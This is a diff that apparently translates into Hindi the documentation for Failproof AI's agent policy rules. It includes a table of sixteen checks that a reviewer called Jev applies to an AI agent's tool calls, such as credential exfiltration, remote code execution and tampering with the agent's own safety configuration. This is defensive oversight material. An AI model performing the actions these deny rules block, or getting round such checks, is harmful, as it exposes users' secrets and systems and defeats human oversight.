+| `warn-background-process` | कठोर | | कोई सिमेंटिक जांच अलग प्रक्रियाओं को कवर नहीं करती। |
+| `warn-repeated-tool-calls` | कठोर | | कॉलों की गिनती करता है; Jev गिनती नहीं कर सकता। |
+| `sanitize-jwt` | कठोर | | टूल आउटपुट को हटाता है; एक टूल-कॉल गेट नहीं। |
+| `sanitize-api-keys` | कठोर | | टूल आउटपुट को हटाता है; एक टूल-कॉल गेट नहीं। |
+| `sanitize-connection-strings` | कठोर | | टूल आउटपुट को हटाता है; एक टूल-कॉल गेट नहीं। |
+| `sanitize-private-key-content` | कठोर | | टूल आउटपुट को हटाता है; एक टूल-कॉल गेट नहीं। |
+| `sanitize-bearer-tokens` | कठोर | | टूल आउटपुट को हटाता है; एक टूल-कॉल गेट नहीं। |
+| `require-commit-before-stop` | कठोर | | एक सत्र-समापन गेट, एक टूल-कॉल गेट नहीं। |
+| `require-push-before-stop` | कठोर | | एक सत्र-समापन गेट, एक टूल-कॉल गेट नहीं। |
+| `require-pr-before-stop` | कठोर | | एक सत्र-समापन गेट, एक टूल-कॉल गेट नहीं। |
+| `require-no-conflicts-before-stop` | कठोर | | एक सत्र-समापन गेट, एक टूल-कॉल गेट नहीं। |
+| `require-ci-green-before-stop` | कठोर | | एक सत्र-समापन गेट, एक टूल-कॉल गेट नहीं। |
 
-## Semantic policy names
+## सिमेंटिक नीति नाम
 
-ये वह checks हैं जो `FailproofAI/jev-policies` घोषित करती है, और values जो `reviewedBy` एक बार इसके install होने के बाद accept करता है। Failproof AI स्वयं कोई भी नहीं भेजता: उन names को बिना उस pack के (या एक और declaring) कोई भी नीति जो उन्हें name देती है reviewable नहीं है। हर एक एक check है जिसे Jev अपने सामने tool call के बारे में answer देता है। **Mode** है जो एक check का जवाब दे सकता है: एक `deny` check strong evidence पर blocks करता है, जबकि एक `instruct` check केवल warn करता है। दोनों एक नीति के deny को खड़ा रखते हैं जब यह fires और उपयोगकर्ता ने कॉल के लिए नहीं पूछा। **User can override** कहता है कि क्या मानव की स्वयं की explicit request इसे clears करता है।
+ये जांचें हैं जो `FailproofAI/jev-policies` घोषित करता है, और मान जो `reviewedBy` स्वीकार करता है एक बार यह स्थापित हो जाता है। Failproof AI स्वयं उनमें से कोई नहीं भेजता: उस पैक के बिना (या एक और जो इन नामों को घोषित करता है), कोई भी नीति जो उनका नाम देती है, समीक्षणीय नहीं है। प्रत्येक एक जांच है Jev इसके सामने टूल कॉल के बारे में उत्तर देता है। **मोड** यह है कि एक जांच क्या उत्तर दे सकती है: एक `deny` जांच मजबूत सबूत पर ब्लॉक करती है, जबकि एक `instruct` जांच केवल चेतावनी देती है। दोनों एक नीति के अस्वीकार को खड़े रखते हैं जब यह फायर करती है और उपयोगकर्ता ने कॉल के लिए नहीं कहा। **उपयोगकर्ता ओवरराइड कर सकता है** यह कहता है कि क्या मानव का स्पष्ट अनुरोध इसे स्पष्ट करता है।
 
-Jev बिल्कुल [Jev checks](/hi/policies/publish-a-pack#jev-checks-in-a-pack) पूछता है जो installed packs घोषित करते हैं, और वे names हैं जो `reviewedBy` accept करता है। एक नाम जो दो packs अलग तरीके से घोषित करते हैं किसी के लिए भी honoured नहीं है। इन सोलह names में से एक जो एक pack द्वारा घोषित किया जाता है जो FailproofAI repository से install नहीं है वह उस pack में ignored है: इसका version कभी नहीं पूछा जाता और FailproofAI के अपने के साथ contest नहीं करता, इसलिए एक third-party pack न तो core pack की policies को clear करने वाली check बन सकता है न ही इनमें से एक check को switch off कर सकता है। एक unreadable pack list, या एक pack जिसकी हर check unusable है, Jev को कुछ भी नहीं छोड़ता पूछने के लिए।
+Jev बिल्कुल [Jev जांचों](/hi/policies/publish-a-pack#jev-checks-in-a-pack) को पूछता है जो स्थापित पैक घोषित करते हैं, और ये वह नाम हैं जो `reviewedBy` स्वीकार करता है। एक नाम जो दो पैक अलग-अलग घोषित करते हैं, किसी के लिए भी सम्मानित नहीं है। इन सोलह नामों में से एक FailproofAI रिपॉजिटरी से स्थापित नहीं किए गए पैक द्वारा घोषित किया गया वह उस पैक में अनदेखा किया जाता है: इसका संस्करण कभी नहीं पूछा जाता और FailproofAI के अपने को प्रतिद्वंद्वी नहीं करता, इसलिए एक तीसरे पक्ष का पैक न तो कोर पैक की नीतियों को स्पष्ट करने वाली जांच बन सकता है और न ही इनमें से किसी भी जांच को बंद कर सकता है। एक अपठनीय पैक सूची, या एक पैक जिसकी हर जांच अप्रयुक्त है, Jev को पूछने के लिए कुछ नहीं छोड़ता है।
 
-| Name | Mode | User can override | What Jev checks |
+| नाम | मोड | उपयोगकर्ता ओवरराइड कर सकता है | Jev क्या जांचता है |
 | --- | --- | --- | --- |
-| `destructive-deletion` | deny | yes | Permanently deleting data that cannot be regenerated। |
-| `production-infra-change` | deny | yes | Changing live infrastructure। |
-| `git-history-rewrite` | deny | yes | Rewriting or discarding shared git history। |
-| `push-to-protected-branch` | instruct | yes | Pushing directly to a protected branch। |
-| `commit-on-protected-branch` | instruct | yes | Committing directly on a protected branch। |
-| `secret-exposure` | deny | yes | Reading or copying credentials। |
-| `credential-exfiltration` | deny | no | Sending secrets or private files off the machine। |
-| `remote-code-execution` | deny | yes | Running code downloaded from the internet। |
-| `privilege-escalation` | deny | yes | Running with elevated privileges। |
-| `database-destruction` | deny | yes | Destroying or mass-modifying database data। |
-| `read-outside-workspace` | instruct | yes | Reading files outside the project। |
-| `agent-config-tampering` | deny | no | Changing the agent's own safety configuration। |
-| `system-modification` | instruct | yes | Changing the system outside the project। |
-| `env-secrets-dump` | instruct | yes | Printing environment secrets। |
-| `external-destructive-action` | deny | yes | An irreversible action through an external tool। |
-| `external-data-egress` | instruct | yes | Sending private data to an external tool। |
+| `destructive-deletion` | deny | हां | स्थायी रूप से डेटा हटाना जिसे पुनर्जनक्षम नहीं किया जा सकता। |
+| `production-infra-change` | deny | हां | लाइव अवसंरचना को बदलना। |
+| `git-history-rewrite` | deny | हां | साझा git इतिहास को फिर से लिखना या त्यागना। |
+| `push-to-protected-branch` | instruct | हां | सीधे संरक्षित शाखा में धकेलना। |
+| `commit-on-protected-branch` | instruct | हां | सीधे संरक्षित शाखा पर कमिट करना। |
+| `secret-exposure` | deny | हां | साख पढ़ना या कॉपी करना। |
+| `credential-exfiltration` | deny | नहीं | मशीन से गुप्त या निजी फाइलें भेजना। |
+| `remote-code-execution` | deny | हां | इंटरनेट से डाउनलोड किए गए कोड को चलाना। |
+| `privilege-escalation` | deny | हां | उन्नत विशेषाधिकार के साथ चलाना। |
+| `database-destruction` | deny | हां | डेटाबेस डेटा को नष्ट करना या व्यापक रूप से संशोधित करना। |
+| `read-outside-workspace` | instruct | हां | प्रोजेक्ट के बाहर फाइलें पढ़ना। |
+| `agent-config-tampering` | deny | नहीं | एजेंट के अपने सुरक्षा कॉन्फ़िगरेशन को बदलना। |
+| `system-modification` | instruct | हां | प्रोजेक्ट के बाहर सिस्टम को बदलना। |
+| `env-secrets-dump` | instruct | हां | पर्यावरण गुप्त को प्रिंट करना। |
+| `external-destructive-action` | deny | हां | बाहरी टूल के माध्यम से एक अपरिवर्तनीय कार्रवाई। |
+| `external-data-egress` | instruct | हां | निजी डेटा को बाहरी टूल में भेजना। |
